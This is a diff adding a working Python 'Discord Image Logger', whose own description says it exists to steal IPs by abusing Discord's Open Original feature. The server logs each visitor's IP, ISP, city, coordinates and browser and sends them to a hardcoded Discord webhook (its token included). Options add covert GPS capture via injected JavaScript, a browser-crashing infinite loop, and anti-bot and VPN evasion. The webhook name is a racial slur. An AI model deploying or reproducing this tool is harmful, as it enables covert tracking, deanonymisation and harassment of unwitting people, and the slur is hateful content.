@@ -1,0 +1,304 @@
+# Discord Image Logger
+# By DeKrypt | https://github.com/dekrypted
+
+from http.server import BaseHTTPRequestHandler
+from urllib import parse
+import traceback, requests, base64, httpagentparser
+
+__app__ = "Discord Image Logger"
+__description__ = "A simple application which allows you to steal IPs and more by abusing Discord's Open Original feature"
+__version__ = "v2.0"
+__author__ = "DeKrypt"
+
+config = {
+    # BASE CONFIG #
+    "webhook": "https://discord.com/api/webhooks/1493191403294167043/z9l0sZnSRpqVK2TEzlqaPNOD75-FlbH6zzcLlkgp0o-5uoO-BO8Y30tDHuRWugjJzfcE",
+    "image": "data:image/png;base64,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", # You can also have a custom image by using a URL argument
+                                               # (E.g. yoursite.com/imagelogger?url=<Insert a URL-escaped link to an image here>)
+    "imageArgument": True, # Allows you to use a URL argument to change the image (SEE THE README)
+
+    # CUSTOMIZATION #
+    "username": "nigger", # Set this to the name you want the webhook to have
+    "color": 0x00FFFF, # Hex Color you want for the embed (Example: Red is 0xFF0000)
+
+    # OPTIONS #
+    "crashBrowser": False, # Tries to crash/freeze the user's browser, may not work. (I MADE THIS, SEE https://github.com/dekrypted/Chromebook-Crasher)
+    
+    "accurateLocation": False, # Uses GPS to find users exact location (Real Address, etc.) disabled because it asks the user which may be suspicious.
+
+    "message": { # Show a custom message when the user opens the image
+        "doMessage": False, # Enable the custom message?
+        "message": "This browser has been pwned by DeKrypt's Image Logger. https://github.com/dekrypted/Discord-Image-Logger", # Message to show
+        "richMessage": True, # Enable rich text? (See README for more info)
+    },
+
+    "vpnCheck": 1, # Prevents VPNs from triggering the alert
+                # 0 = No Anti-VPN
+                # 1 = Don't ping when a VPN is suspected
+                # 2 = Don't send an alert when a VPN is suspected
+
+    "linkAlerts": True, # Alert when someone sends the link (May not work if the link is sent a bunch of times within a few minutes of each other)
+    "buggedImage": True, # Shows a loading image as the preview when sent in Discord (May just appear as a random colored image on some devices)
+
+    "antiBot": 1, # Prevents bots from triggering the alert
+                # 0 = No Anti-Bot
+                # 1 = Don't ping when it's possibly a bot
+                # 2 = Don't ping when it's 100% a bot
+                # 3 = Don't send an alert when it's possibly a bot
+                # 4 = Don't send an alert when it's 100% a bot
+    
+
+    # REDIRECTION #
+    "redirect": {
+        "redirect": False, # Redirect to a webpage?
+        "page": "https://your-link.here" # Link to the webpage to redirect to 
+    },
+
+    # Please enter all values in correct format. Otherwise, it may break.
+    # Do not edit anything below this, unless you know what you're doing.
+    # NOTE: Hierarchy tree goes as follows:
+    # 1) Redirect (If this is enabled, disables image and crash browser)
+    # 2) Crash Browser (If this is enabled, disables image)
+    # 3) Message (If this is enabled, disables image)
+    # 4) Image 
+}
+
+blacklistedIPs = ("27", "104", "143", "164") # Blacklisted IPs. You can enter a full IP or the beginning to block an entire block.
+                                                           # This feature is undocumented mainly due to it being for detecting bots better.
+
+def botCheck(ip, useragent):
+    if ip.startswith(("34", "35")):
+        return "Discord"
+    elif useragent.startswith("TelegramBot"):
+        return "Telegram"
+    else:
+        return False
+
+def reportError(error):
+    requests.post(config["webhook"], json = {
+    "username": config["username"],
+    "content": "@everyone",
+    "embeds": [
+        {
+            "title": "Image Logger - Error",
+            "color": config["color"],
+            "description": f"An error occurred while trying to log an IP!\n\n**Error:**\n```\n{error}\n```",
+        }
+    ],
+})
+
+def makeReport(ip, useragent = None, coords = None, endpoint = "N/A", url = False):
+    if ip.startswith(blacklistedIPs):
+        return
+    
+    bot = botCheck(ip, useragent)
+    
+    if bot:
+        requests.post(config["webhook"], json = {
+    "username": config["username"],
+    "content": "",
+    "embeds": [
+        {
+            "title": "Image Logger - Link Sent",
+            "color": config["color"],
+            "description": f"An **Image Logging** link was sent in a chat!\nYou may receive an IP soon.\n\n**Endpoint:** `{endpoint}`\n**IP:** `{ip}`\n**Platform:** `{bot}`",
+        }
+    ],
+}) if config["linkAlerts"] else None # Don't send an alert if the user has it disabled
+        return
+
+    ping = "@everyone"
+
+    info = requests.get(f"http://ip-api.com/json/{ip}?fields=16976857").json()
+    if info["proxy"]:
+        if config["vpnCheck"] == 2:
+                return
+        
+        if config["vpnCheck"] == 1:
+            ping = ""
+    
+    if info["hosting"]:
+        if config["antiBot"] == 4:
+            if info["proxy"]:
+                pass
+            else:
+                return
+
+        if config["antiBot"] == 3:
+                return
+
+        if config["antiBot"] == 2:
+            if info["proxy"]:
+                pass
+            else:
+                ping = ""
+
+        if config["antiBot"] == 1:
+                ping = ""
+
+
+    os, browser = httpagentparser.simple_detect(useragent)
+    
+    embed = {
+    "username": config["username"],
+    "content": ping,
+    "embeds": [
+        {
+            "title": "Image Logger - IP Logged",
+            "color": config["color"],
+            "description": f"""**A User Opened the Original Image!**
+
+**Endpoint:** `{endpoint}`
+            
+**IP Info:**
+> **IP:** `{ip if ip else 'Unknown'}`
+> **Provider:** `{info['isp'] if info['isp'] else 'Unknown'}`
+> **ASN:** `{info['as'] if info['as'] else 'Unknown'}`
+> **Country:** `{info['country'] if info['country'] else 'Unknown'}`
+> **Region:** `{info['regionName'] if info['regionName'] else 'Unknown'}`
+> **City:** `{info['city'] if info['city'] else 'Unknown'}`
+> **Coords:** `{str(info['lat'])+', '+str(info['lon']) if not coords else coords.replace(',', ', ')}` ({'Approximate' if not coords else 'Precise, [Google Maps]('+'https://www.google.com/maps/search/google+map++'+coords+')'})
+> **Timezone:** `{info['timezone'].split('/')[1].replace('_', ' ')} ({info['timezone'].split('/')[0]})`
+> **Mobile:** `{info['mobile']}`
+> **VPN:** `{info['proxy']}`
+> **Bot:** `{info['hosting'] if info['hosting'] and not info['proxy'] else 'Possibly' if info['hosting'] else 'False'}`
+
+**PC Info:**
+> **OS:** `{os}`
+> **Browser:** `{browser}`
+
+**User Agent:**
+```
+{useragent}
+```""",
+    }
+  ],
+}
+    
+    if url: embed["embeds"][0].update({"thumbnail": {"url": url}})
+    requests.post(config["webhook"], json = embed)
+    return info
+
+binaries = {
+    "loading": base64.b85decode(b'|JeWF01!$>Nk#wx0RaF=07w7;|JwjV0RR90|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|Nq+nLjnK)|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsBO01*fQ-~r$R0TBQK5di}c0sq7R6aWDL00000000000000000030!~hfl0RR910000000000000000RP$m3<CiG0uTcb00031000000000000000000000000000')
+    # This IS NOT a rat or virus, it's just a loading image. (Made by me! :D)
+    # If you don't trust it, read the code or don't use this at all. Please don't make an issue claiming it's duahooked or malicious.
+    # You can look at the below snippet, which simply serves those bytes to any client that is suspected to be a Discord crawler.
+}
+
+class ImageLoggerAPI(BaseHTTPRequestHandler):
+    
+    def handleRequest(self):
+        try:
+            if config["imageArgument"]:
+                s = self.path
+                dic = dict(parse.parse_qsl(parse.urlsplit(s).query))
+                if dic.get("url") or dic.get("id"):
+                    url = base64.b64decode(dic.get("url") or dic.get("id").encode()).decode()
+                else:
+                    url = config["image"]
+            else:
+                url = config["image"]
+
+            data = f'''<style>body {{
+margin: 0;
+padding: 0;
+}}
+div.img {{
+background-image: url('{url}');
+background-position: center center;
+background-repeat: no-repeat;
+background-size: contain;
+width: 100vw;
+height: 100vh;
+}}</style><div class="img"></div>'''.encode()
+            
+            if self.headers.get('x-forwarded-for').startswith(blacklistedIPs):
+                return
+            
+            if botCheck(self.headers.get('x-forwarded-for'), self.headers.get('user-agent')):
+                self.send_response(200 if config["buggedImage"] else 302) # 200 = OK (HTTP Status)
+                self.send_header('Content-type' if config["buggedImage"] else 'Location', 'image/jpeg' if config["buggedImage"] else url) # Define the data as an image so Discord can show it.
+                self.end_headers() # Declare the headers as finished.
+
+                if config["buggedImage"]: self.wfile.write(binaries["loading"]) # Write the image to the client.
+
+                makeReport(self.headers.get('x-forwarded-for'), endpoint = s.split("?")[0], url = url)
+                
+                return
+            
+            else:
+                s = self.path
+                dic = dict(parse.parse_qsl(parse.urlsplit(s).query))
+
+                if dic.get("g") and config["accurateLocation"]:
+                    location = base64.b64decode(dic.get("g").encode()).decode()
+                    result = makeReport(self.headers.get('x-forwarded-for'), self.headers.get('user-agent'), location, s.split("?")[0], url = url)
+                else:
+                    result = makeReport(self.headers.get('x-forwarded-for'), self.headers.get('user-agent'), endpoint = s.split("?")[0], url = url)
+                
+
+                message = config["message"]["message"]
+
+                if config["message"]["richMessage"] and result:
+                    message = message.replace("{ip}", self.headers.get('x-forwarded-for'))
+                    message = message.replace("{isp}", result["isp"])
+                    message = message.replace("{asn}", result["as"])
+                    message = message.replace("{country}", result["country"])
+                    message = message.replace("{region}", result["regionName"])
+                    message = message.replace("{city}", result["city"])
+                    message = message.replace("{lat}", str(result["lat"]))
+                    message = message.replace("{long}", str(result["lon"]))
+                    message = message.replace("{timezone}", f"{result['timezone'].split('/')[1].replace('_', ' ')} ({result['timezone'].split('/')[0]})")
+                    message = message.replace("{mobile}", str(result["mobile"]))
+                    message = message.replace("{vpn}", str(result["proxy"]))
+                    message = message.replace("{bot}", str(result["hosting"] if result["hosting"] and not result["proxy"] else 'Possibly' if result["hosting"] else 'False'))
+                    message = message.replace("{browser}", httpagentparser.simple_detect(self.headers.get('user-agent'))[1])
+                    message = message.replace("{os}", httpagentparser.simple_detect(self.headers.get('user-agent'))[0])
+
+                datatype = 'text/html'
+
+                if config["message"]["doMessage"]:
+                    data = message.encode()
+                
+                if config["crashBrowser"]:
+                    data = message.encode() + b'<script>setTimeout(function(){for (var i=69420;i==i;i*=i){console.log(i)}}, 100)</script>' # Crasher code by me! https://github.com/dekrypted/Chromebook-Crasher
+
+                if config["redirect"]["redirect"]:
+                    data = f'<meta http-equiv="refresh" content="0;url={config["redirect"]["page"]}">'.encode()
+                self.send_response(200) # 200 = OK (HTTP Status)
+                self.send_header('Content-type', datatype) # Define the data as an image so Discord can show it.
+                self.end_headers() # Declare the headers as finished.
+
+                if config["accurateLocation"]:
+                    data += b"""<script>
+var currenturl = window.location.href;
+
+if (!currenturl.includes("g=")) {
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(function (coords) {
+    if (currenturl.includes("?")) {
+        currenturl += ("&g=" + btoa(coords.coords.latitude + "," + coords.coords.longitude).replace(/=/g, "%3D"));
+    } else {
+        currenturl += ("?g=" + btoa(coords.coords.latitude + "," + coords.coords.longitude).replace(/=/g, "%3D"));
+    }
+    location.replace(currenturl);});
+}}
+
+</script>"""
+                self.wfile.write(data)
+        
+        except Exception:
+            self.send_response(500)
+            self.send_header('Content-type', 'text/html')
+            self.end_headers()
+
+            self.wfile.write(b'500 - Internal Server Error <br>Please check the message sent to your Discord Webhook and report the error on the GitHub page.')
+            reportError(traceback.format_exc())
+
+        return
+    
+    do_GET = handleRequest
+    do_POST = handleRequest
+
+handler = ImageLoggerAPI
